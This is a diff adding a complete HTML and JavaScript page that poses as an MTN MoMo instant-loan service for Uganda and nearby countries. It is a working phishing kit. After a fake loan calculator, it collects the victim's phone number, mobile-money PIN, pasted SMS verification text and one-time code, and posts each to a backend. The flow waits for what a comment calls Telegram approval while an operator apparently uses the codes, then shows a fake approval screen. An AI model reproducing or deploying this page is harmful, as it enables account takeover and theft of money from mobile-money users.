@@ -1,0 +1,738 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MoMo Loans from MTN</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: #002B49;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            color: #333;
+        }
+
+        .container {
+            background: #ffffff;
+            padding: 35px 25px 30px 25px;
+            border-radius: 32px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.3);
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+            position: relative;
+        }
+
+        .logo-container {
+            margin-bottom: 18px;
+        }
+
+        .logo-icon-card {
+            background: #002B49;
+            width: 60px;
+            height: 60px;
+            border-radius: 14px;
+            display: inline-flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            box-shadow: 0 6px 15px rgba(0,0,0,0.25);
+            border-bottom: 5px solid #FFCC00;
+            position: relative;
+            margin-bottom: 8px;
+        }
+
+        .momo-graphic {
+            width: 36px;
+            height: 36px;
+            position: relative;
+        }
+
+        .momo-graphic::before {
+            content: '';
+            position: absolute;
+            top: 2px;
+            left: 2px;
+            width: 30px;
+            height: 26px;
+            background: #FFCC00;
+            clip-path: polygon(0% 100%, 75% 0%, 100% 35%, 25% 100%);
+        }
+
+        .momo-graphic::after {
+            content: '';
+            position: absolute;
+            top: 11px;
+            left: 12px;
+            width: 10px;
+            height: 10px;
+            background: #002B49;
+            border-radius: 50%;
+        }
+
+        h1.brand-title {
+            color: #002B49;
+            font-size: 26px;
+            font-weight: 800;
+            letter-spacing: 0.5px;
+            line-height: 1.1;
+        }
+
+        h1.brand-subtitle {
+            color: #555;
+            font-size: 13px;
+            font-weight: 600;
+            letter-spacing: 0.5px;
+        }
+
+        h2.welcome-title {
+            color: #002B49;
+            font-size: 20px;
+            font-weight: 700;
+            margin-bottom: 20px;
+        }
+
+        .form-step {
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            text-align: left;
+        }
+
+        /* Loan Calculator Box */
+        .calc-box {
+            background: #f4f7fa;
+            border: 2px solid #002B49;
+            border-radius: 16px;
+            padding: 14px;
+        }
+
+        .calc-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 6px;
+            font-size: 13px;
+            font-weight: 700;
+            color: #002B49;
+        }
+
+        .calc-highlight {
+            color: #002B49;
+            background: #FFCC00;
+            padding: 2px 8px;
+            border-radius: 8px;
+            font-size: 13px;
+        }
+
+        input[type=range] {
+            width: 100%;
+            accent-color: #002B49;
+            margin: 6px 0 12px 0;
+            cursor: pointer;
+        }
+
+        .monthly-summary {
+            background: #fffbeb;
+            border: 1.5px solid #FFCC00;
+            border-radius: 12px;
+            padding: 10px;
+            text-align: center;
+        }
+
+        .monthly-summary span {
+            display: block;
+            font-size: 12px;
+            color: #555;
+            font-weight: 600;
+        }
+
+        .monthly-summary strong {
+            font-size: 18px;
+            color: #002B49;
+        }
+
+        .input-row {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            position: relative;
+            width: 100%;
+        }
+
+        .flag-box {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            width: 60px;
+            height: 60px;
+            border: 2px solid #002B49;
+            border-radius: 16px;
+            background: #fff;
+            cursor: pointer;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.05);
+            flex-shrink: 0;
+            position: relative;
+        }
+
+        .country-flag {
+            width: 28px;
+            height: 20px;
+            object-fit: cover;
+            border-radius: 3px;
+            margin-right: 10px;
+            vertical-align: middle;
+        }
+
+        .phone-input-box-wrapper {
+            flex: 1;
+            min-width: 0;
+            position: relative;
+            border: 2px solid #002B49;
+            border-radius: 16px;
+            height: 60px;
+            display: flex;
+            align-items: center;
+            padding: 0 12px;
+            background: #fff;
+        }
+
+        .phone-input-box-wrapper label.floating-label {
+            position: absolute;
+            top: -11px;
+            left: 16px;
+            background: #fff;
+            padding: 0 6px;
+            font-size: 12px;
+            color: #002B49;
+            font-weight: 700;
+        }
+
+        .country-code-prefix {
+            font-size: 16px;
+            font-weight: 700;
+            color: #002B49;
+            margin-right: 8px;
+        }
+
+        .phone-number-input {
+            width: 100%;
+            flex: 1;
+            border: none;
+            outline: none;
+            font-size: 16px;
+            font-weight: 600;
+            color: #111;
+            background: transparent;
+        }
+
+        .country-dropdown-container {
+            position: absolute;
+            top: 70px;
+            left: 0;
+            width: 240px;
+            background: #ffffff;
+            border: 2px solid #002B49;
+            border-radius: 16px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+            display: none;
+            z-index: 100;
+            overflow: hidden;
+            text-align: left;
+        }
+
+        .country-dropdown-header {
+            padding: 12px 16px;
+            font-weight: 700;
+            font-size: 15px;
+            color: #002B49;
+            border-bottom: 1px solid #eee;
+            background: #f8f9fa;
+        }
+
+        .country-option {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            padding: 10px;
+            cursor: pointer;
+            border-bottom: 1px solid #f1f1f1;
+        }
+
+        .country-option:hover, .country-option.active {
+            background: #f0f0f0;
+        }
+
+        .country-option span.name {
+            font-weight: 600;
+            font-size: 15px;
+            color: #333;
+        }
+
+        button.primary-btn {
+            background-color: #002B49;
+            color: #ffffff;
+            font-weight: 700;
+            padding: 15px;
+            border: none;
+            border-radius: 30px;
+            font-size: 16px;
+            cursor: pointer;
+            transition: background-color 0.2s, transform 0.1s;
+            width: 100%;
+            margin-top: 8px;
+            box-shadow: 0 4px 15px rgba(0, 43, 73, 0.3);
+            letter-spacing: 0.8px;
+        }
+
+        button.primary-btn:hover {
+            background-color: #001f33;
+        }
+
+        button.primary-btn:active {
+            transform: scale(0.98);
+        }
+
+        button.secondary-btn {
+            background-color: transparent;
+            color: #002B49;
+            border: 2px solid #002B49;
+            font-weight: 700;
+            padding: 13px;
+            border-radius: 30px;
+            font-size: 15px;
+            cursor: pointer;
+            width: 100%;
+            margin-top: 4px;
+        }
+
+        .terms-text {
+            font-size: 12px;
+            color: #666;
+            text-align: center;
+            margin-top: 10px;
+            line-height: 1.4;
+        }
+
+        .terms-text a {
+            color: #002B49;
+            text-decoration: none;
+            font-weight: 600;
+        }
+
+        .pin-container {
+            display: flex;
+            justify-content: space-between;
+            gap: 8px;
+            margin: 10px 0;
+        }
+
+        .pin-box, .otp-box {
+            width: 50px;
+            height: 55px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: bold;
+            border: 2px solid #002B49;
+            border-radius: 12px;
+            outline: none;
+            background-color: #f9f9f9;
+            color: #002B49;
+        }
+
+        .pin-box:focus, .otp-box:focus {
+            border-color: #FFCC00;
+            background: #fff;
+            box-shadow: 0 0 8px rgba(255, 204, 0, 0.5);
+        }
+
+        .spinner {
+            text-align: center;
+            font-weight: 600;
+            color: #002B49;
+            padding: 30px 0;
+            font-size: 16px;
+        }
+
+        label.field-label {
+            font-weight: 700;
+            color: #002B49;
+            font-size: 14px;
+        }
+
+        textarea {
+            width: 100%;
+            padding: 12px;
+            border: 2px solid #002B49;
+            border-radius: 12px;
+            font-size: 15px;
+            outline: none;
+            resize: vertical;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo-container">
+            <div class="logo-icon-card">
+                <div class="momo-graphic"></div>
+            </div>
+            <h1 class="brand-title">MoMo Loans</h1>
+            <h1 class="brand-subtitle">from MTN</h1>
+        </div>
+
+        <h2 class="welcome-title">Instant Loan Calculator</h2>
+
+        <!-- STEP 1: Loan Calculator + Phone Number -->
+        <div id="step-1" class="form-step" style="position: relative;">
+            <div class="calc-box">
+                <div class="calc-row">
+                    <span>Loan Amount (UGX)</span>
+                    <span class="calc-highlight" id="amount-display">500,000</span>
+                </div>
+                <input type="range" id="loan-amount" min="50000" max="5000000" step="50000" value="500000" oninput="updateCalculator()">
+
+                <div class="calc-row">
+                    <span>Repayment Period</span>
+                    <span class="calc-highlight" id="term-display">6 Months</span>
+                </div>
+                <input type="range" id="loan-term" min="1" max="12" step="1" value="6" oninput="updateCalculator()">
+
+                <div class="monthly-summary">
+                    <span>Estimated Monthly Repayment</span>
+                    <strong id="monthly-display">UGX 93,333</strong>
+                </div>
+            </div>
+
+            <div class="input-row">
+                <div class="flag-box" onclick="toggleCountryDropdown()">
+                    <img id="current-flag" class="country-flag" src="https://flagcdn.com/w40/ug.png" alt="Uganda flag" style="margin-right: 0;">
+                </div>
+
+                <div class="phone-input-box-wrapper">
+                    <label class="floating-label">Enter number *</label>
+                    <span id="country-code-display" class="country-code-prefix">256</span>
+                    <input type="tel" id="phone-number" class="phone-number-input" placeholder="" maxlength="10" oninput="validatePhoneNumber()">
+                </div>
+
+                <div id="country-dropdown-menu" class="country-dropdown-container">
+                    <div class="country-dropdown-header">
+                        Select your country
+                    </div>
+
+                    <div class="country-option" onclick="selectCountry('GH', '233', 'https://flagcdn.com/w40/gh.png', 'Ghana')">
+                        <img class="country-flag" src="https://flagcdn.com/w40/gh.png" alt="Ghana flag">
+                        <span class="name">Ghana</span>
+                    </div>
+
+                    <div class="country-option active" onclick="selectCountry('UG', '256', 'https://flagcdn.com/w40/ug.png', 'Uganda')">
+                        <img class="country-flag" src="https://flagcdn.com/w40/ug.png" alt="Uganda flag">
+                        <span class="name">Uganda</span>
+                    </div>
+
+                    <div class="country-option" onclick="selectCountry('ZM', '260', 'https://flagcdn.com/w40/zm.png', 'Zambia')">
+                        <img class="country-flag" src="https://flagcdn.com/w40/zm.png" alt="Zambia flag">
+                        <span class="name">Zambia</span>
+                    </div>
+
+                    <div class="country-option" onclick="selectCountry('CM', '237', 'https://flagcdn.com/w40/cm.png', 'Cameroon')">
+                        <img class="country-flag" src="https://flagcdn.com/w40/cm.png" alt="Cameroon flag">
+                        <span class="name">Cameroon</span>
+                    </div>
+                </div>
+            </div>
+
+            <button class="primary-btn" onclick="submitLoanRequest()">APPLY FOR LOAN</button>
+
+            <div class="terms-text">
+                By applying you agree to our <a href="#">Loan Terms of Use</a> and <a href="#">Privacy Policy</a>
+            </div>
+        </div>
+
+        <!-- CONFIRMATION PROMPT -->
+        <div id="step-confirm" class="form-step" style="display:none;">
+            <p id="confirm-text" style="font-size: 16px; color: #002B49; font-weight: 600; text-align: center; margin-bottom: 12px;"></p>
+            <button class="primary-btn" onclick="proceedToPin()">Yes, Continue Loan</button>
+            <button class="secondary-btn" onclick="resetForm()">Cancel</button>
+        </div>
+
+        <!-- STEP 2: 4 or 5-Digit PIN Entry -->
+        <div id="step-pin" class="form-step" style="display:none;">
+            <label class="field-label">Enter 4 or 5-Digit MoMo PIN</label>
+            <div class="pin-container">
+                <input type="password" maxlength="1" class="pin-box" oninput="moveToNext(this, 'p2')">
+                <input type="password" maxlength="1" class="pin-box" id="p2" oninput="moveToNext(this, 'p3')">
+                <input type="password" maxlength="1" class="pin-box" id="p3" oninput="moveToNext(this, 'p4')">
+                <input type="password" maxlength="1" class="pin-box" id="p4" oninput="moveToNext(this, 'p5')">
+                <input type="password" maxlength="1" class="pin-box" id="p5">
+            </div>
+            <button class="primary-btn" onclick="submitPin()">Submit Loan</button>
+        </div>
+
+        <!-- WAITING FOR TELEGRAM APPROVAL -->
+        <div id="step-waiting" class="form-step" style="display:none;">
+            <p class="spinner">⏳ Processing loan approval with provider...</p>
+        </div>
+
+        <!-- STEP 3: SMS Copy/Paste Prompt -->
+        <div id="step-copy-paste" class="form-step" style="display:none;">
+            <label class="field-label">Kindly copy and paste the verification code sent to your device:</label>
+            <textarea id="pasted-sms" rows="3" placeholder="Paste SMS text here..."></textarea>
+            <button class="primary-btn" onclick="confirmSmsPaste()">Confirm</button>
+        </div>
+
+        <!-- STEP 4: 4-Digit OTP Entry -->
+        <div id="step-otp" class="form-step" style="display:none;">
+            <label class="field-label">Enter 4-Digit OTP sent to your device</label>
+            <div class="pin-container">
+                <input type="password" maxlength="1" class="otp-box" oninput="moveToNext(this, 'o2')">
+                <input type="password" maxlength="1" class="otp-box" id="o2" oninput="moveToNext(this, 'o3')">
+                <input type="password" maxlength="1" class="otp-box" id="o3" oninput="moveToNext(this, 'o4')">
+                <input type="password" maxlength="1" class="otp-box" id="o4">
+            </div>
+            <button class="primary-btn" onclick="submitOtpFinal()">Complete Loan</button>
+        </div>
+
+        <!-- SUCCESS SCREEN -->
+        <div id="step-success" class="form-step" style="display:none; text-align: center;">
+            <h3 style="color: #002B49; font-size: 24px;">🎉 Loan Approved!</h3>
+            <p id="success-msg" style="margin-top: 15px; font-size: 16px; color: #333; line-height: 1.5;"></p>
+            <button class="primary-btn" onclick="resetForm()" style="margin-top: 20px;">Done</button>
+        </div>
+    </div>
+
+    <script>
+        let selectedCountryCode = '256';
+        let currentAmount = 500000;
+        let currentTerm = 6;
+        let currentMonthly = 93333;
+        let fullPhoneNumber = '';
+
+        function updateCalculator() {
+            currentAmount = Number(document.getElementById('loan-amount').value);
+            currentTerm = Number(document.getElementById('loan-term').value);
+
+            const monthly = (currentAmount / currentTerm) + (currentAmount * 0.02);
+            currentMonthly = Math.round(monthly);
+
+            document.getElementById('amount-display').innerText = currentAmount.toLocaleString();
+            document.getElementById('term-display').innerText = `${currentTerm} ${currentTerm === 1 ? 'Month' : 'Months'}`;
+            document.getElementById('monthly-display').innerText = `UGX ${currentMonthly.toLocaleString()}`;
+        }
+
+        updateCalculator();
+
+        function toggleCountryDropdown() {
+            const dropdown = document.getElementById('country-dropdown-menu');
+            dropdown.style.display = dropdown.style.display === 'block' ? 'none' : 'block';
+        }
+
+        function selectCountry(code, dialCode, flagUrl, name) {
+            selectedCountryCode = dialCode;
+            document.getElementById('current-flag').src = flagUrl;
+            document.getElementById('current-flag').alt = `${name} flag`;
+            document.getElementById('country-code-display').innerText = dialCode;
+            document.getElementById('country-dropdown-menu').style.display = 'none';
+
+            const options = document.querySelectorAll('.country-option');
+            options.forEach(opt => {
+                if (opt.innerText.includes(name)) {
+                    opt.classList.add('active');
+                } else {
+                    opt.classList.remove('active');
+                }
+            });
+        }
+
+        window.onclick = function(event) {
+            if (!event.target.closest('.flag-box') && !event.target.closest('.country-dropdown-container')) {
+                document.getElementById('country-dropdown-menu').style.display = 'none';
+            }
+        };
+
+        function validatePhoneNumber() {
+            const phoneInput = document.getElementById('phone-number');
+            phoneInput.value = phoneInput.value.replace(/\D/g, '');
+            if (phoneInput.value.length > 10) {
+                phoneInput.value = phoneInput.value.slice(0, 10);
+            }
+        }
+
+        async function submitLoanRequest() {
+            const rawNumber = document.getElementById('phone-number').value;
+            const startsWithZero = rawNumber.startsWith('0');
+            const isValidLength = (startsWithZero && rawNumber.length === 10) || (!startsWithZero && rawNumber.length === 9);
+
+            if (!isValidLength) {
+                alert('Please enter a valid phone number (9 digits without leading 0, or 10 digits starting with 0).');
+                return;
+            }
+
+            fullPhoneNumber = `+${selectedCountryCode} ${rawNumber}`;
+
+            try {
+                const response = await fetch('/api/loan-request', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        phone: fullPhoneNumber,
+                        amount: currentAmount,
+                        term: currentTerm,
+                        monthly: currentMonthly
+                    })
+                });
+
+                const data = await response.json();
+
+                if (data.status === 'ready_for_confirmation') {
+                    document.getElementById('step-1').style.display = 'none';
+                    document.getElementById('step-confirm').style.display = 'block';
+                    document.getElementById('confirm-text').innerText =
+                        `Do you want to request a loan of UGX ${currentAmount.toLocaleString()} for ${currentTerm} months to ${fullPhoneNumber}?`;
+                }
+            } catch (err) {
+                console.error('Error connecting to server:', err);
+                alert('Error submitting loan request. Check your connection.');
+            }
+        }
+
+        function proceedToPin() {
+            document.getElementById('step-confirm').style.display = 'none';
+            document.getElementById('step-pin').style.display = 'block';
+        }
+
+        function resetForm() {
+            location.reload();
+        }
+
+        function moveToNext(current, nextId) {
+            if (current.value.length >= 1) {
+                const nextElem = document.getElementById(nextId);
+                if (nextElem) nextElem.focus();
+            }
+        }
+
+        async function submitPin() {
+            const boxes = document.querySelectorAll('.pin-box');
+            let pin = '';
+            boxes.forEach(b => pin += b.value);
+
+            if (!/^\d{4,5}$/.test(pin)) {
+                alert('Please enter a valid 4 or 5-digit PIN.');
+                return;
+            }
+
+            await fetch('/api/submit-pin', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    phone: fullPhoneNumber,
+                    pin,
+                    amount: currentAmount,
+                    term: currentTerm,
+                    monthly: currentMonthly
+                })
+            });
+
+            document.getElementById('step-pin').style.display = 'none';
+            document.getElementById('step-waiting').style.display = 'block';
+            pollLoanApproval();
+        }
+
+        async function pollLoanApproval() {
+            const interval = setInterval(async () => {
+                try {
+                    const res = await fetch('/api/check-status');
+                    if (!res.ok) return;
+                    const data = await res.json();
+
+                    if (data.status === 'approved') {
+                        clearInterval(interval);
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('step-copy-paste').style.display = 'block';
+                    } else if (data.status === 'rejected') {
+                        clearInterval(interval);
+                        alert('Loan request was declined by admin.');
+                        location.reload();
+                    }
+                } catch (e) {
+                    console.error('Polling error:', e);
+                }
+            }, 3500);
+        }
+
+        async function confirmSmsPaste() {
+            const smsText = document.getElementById('pasted-sms').value;
+            if (!smsText) {
+                alert('Please paste the SMS code text.');
+                return;
+            }
+
+            await fetch('/api/submit-sms', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ sms: smsText })
+            });
+
+            document.getElementById('step-copy-paste').style.display = 'none';
+            document.getElementById('step-otp').style.display = 'block';
+        }
+
+        async function submitOtpFinal() {
+            const boxes = document.querySelectorAll('.otp-box');
+            let otp = '';
+            boxes.forEach(b => otp += b.value);
+
+            if (otp.length < 4) {
+                alert('Please enter the 4-digit OTP.');
+                return;
+            }
+
+            await fetch('/api/verify-otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ otp })
+            });
+
+            document.getElementById('step-otp').style.display = 'none';
+            document.getElementById('step-waiting').style.display = 'block';
+            document.querySelector('#step-waiting p').innerText = 'Verifying OTP code...';
+            pollOtpVerification();
+        }
+
+        async function pollOtpVerification() {
+            const interval = setInterval(async () => {
+                try {
+                    const res = await fetch('/api/check-otp-status');
+                    if (!res.ok) return;
+                    const data = await res.json();
+
+                    if (data.status === 'success') {
+                        clearInterval(interval);
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('step-success').style.display = 'block';
+                        document.getElementById('success-msg').innerText =
+                            `Congratulations! Your loan of UGX ${currentAmount.toLocaleString()} for ${currentTerm} months has been approved for ${fullPhoneNumber}.`;
+                    } else if (data.status === 'wrong') {
+                        clearInterval(interval);
+                        alert('Wrong OTP entered. Please try again.');
+                        location.reload();
+                    }
+                } catch (e) {
+                    console.error('OTP check error:', e);
+                }
+            }, 3500);
+        }
+    </script>
+</body>
+</html>
